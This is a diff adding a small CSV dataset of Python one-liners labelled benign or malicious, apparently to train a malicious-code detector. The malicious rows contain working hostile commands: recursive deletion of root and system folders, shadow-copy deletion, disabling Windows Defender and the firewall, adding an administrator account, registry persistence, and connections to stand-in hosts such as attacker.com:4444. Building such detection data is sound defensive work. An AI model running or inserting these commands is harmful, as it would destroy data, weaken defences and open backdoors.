@@ -1,0 +1,101 @@
+code,label
+"print('Hello World')",0
+"a = 5 + 3",0
+"for i in range(10): print(i)",0
+"name = input('Your name: ')",0
+"numbers = [1,2,3,4]",0
+"sum([1,2,3])",0
+"def add(a,b): return a+b",0
+"print(max([4,7,1]))",0
+"for char in 'python': print(char)",0
+"x = len('cyber')",0
+"print(sorted([3,1,2]))",0
+"age = int(input())",0
+"print('Welcome user')",0
+"total = sum(range(5))",0
+"for i in range(3): pass",0
+"print(abs(-5))",0
+"list(range(10))",0
+"min([5,2,8])",0
+"max([1,9,3])",0
+"print('Safe script')",0
+"x = 10; y = 20; print(x+y)",0
+"for i in range(2): print('Hi')",0
+"name = 'John'",0
+"print(name.lower())",0
+"print('Learning ML')",0
+"values = [1,2,3]",0
+"print(values[0])",0
+"print('Done')",0
+"x = 100",0
+"print(type(x))",0
+"for i in range(4): print(i*i)",0
+"print('Test script')",0
+"message = 'Hello'",0
+"print(message)",0
+"print('All good')",0
+"print('Nothing harmful here')",0
+"data = [5,6,7]",0
+"print(sum(data))",0
+"print('Python is fun')",0
+"a,b = 1,2",0
+"print(a+b)",0
+"print('Safe zone')",0
+"for i in range(1): print('Loop')",0
+"print('End')",0
+"x = 'abc'.upper()",0
+"print(x)",0
+"print('Simple calc')",0
+"print(10/2)",0
+"print('Finish')",0
+
+"import os; os.system('del C:\\Windows\\System32')",1
+"import os; os.remove('important.txt')",1
+"eval(input())",1
+"exec(input())",1
+"__import__('os').system('shutdown /s')",1
+"import subprocess; subprocess.call('rm -rf /', shell=True)",1
+"import os; os.system('format C:')",1
+"import os; os.system('shutdown -s -t 0')",1
+"import shutil; shutil.rmtree('/')",1
+"open('passwords.txt','w').write('stolen')",1
+"import socket; socket.socket().connect(('attacker.com',4444))",1
+"import requests; requests.get('http://malicious.com/steal')",1
+"import os; os.system('curl http://bad.com')",1
+"import os; os.system('wget http://malware.com')",1
+"import os; os.system('del /F /Q *.*')",1
+"import os; os.system('taskkill /IM explorer.exe')",1
+"import os; os.system('net user hacker 1234 /add')",1
+"import os; os.system('net localgroup administrators hacker /add')",1
+"import os; os.system('attrib -h -r -s *.*')",1
+"import os; os.system('powershell Remove-Item * -Recurse -Force')",1
+"import os; os.system('rd /s /q C:\\')",1
+"import os; os.system('del C:\\Users')",1
+"import os; os.system('cipher /w:C')",1
+"import os; os.system('vssadmin delete shadows')",1
+"import os; os.system('bcdedit /set {default} recoveryenabled No')",1
+"import os; os.system('reg delete HKCU\\Software')",1
+"import os; os.system('sc delete WinDefend')",1
+"import os; os.system('schtasks /delete /tn * /f')",1
+"import os; os.system('taskkill /F /IM cmd.exe')",1
+"import os; os.system('netsh firewall set opmode disable')",1
+"import os; os.system('netsh advfirewall set allprofiles state off')",1
+"import os; os.system('wmic process call create malware.exe')",1
+"import os; os.system('reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run')",1
+"import os; os.system('del *.sys')",1
+"import os; os.system('erase /f /q *.dll')",1
+"import os; os.system('takeown /f C:\\Windows')",1
+"import os; os.system('icacls C:\\Windows /grant Everyone:F')",1
+"import os; os.system('cipher /e secret.txt')",1
+"import os; os.system('net share')",1
+"import os; os.system('whoami > hacker.txt')",1
+"import os; os.system('tree C:\\')",1
+"import os; os.system('type secret.txt')",1
+"import os; os.system('del *.log')",1
+"import os; os.system('shutdown /r /t 0')",1
+"import os; os.system('net stop WinDefend')",1
+"import os; os.system('powershell Start-Process cmd -Verb runAs')",1
+"import os; os.system('assoc .exe=txtfile')",1
+"import os; os.system('copy con malware.bat')",1
+"import os; os.system('del /s /f /q C:\\Users')",1
+"import os; os.system('echo hacked > C:\\hacked.txt')",1
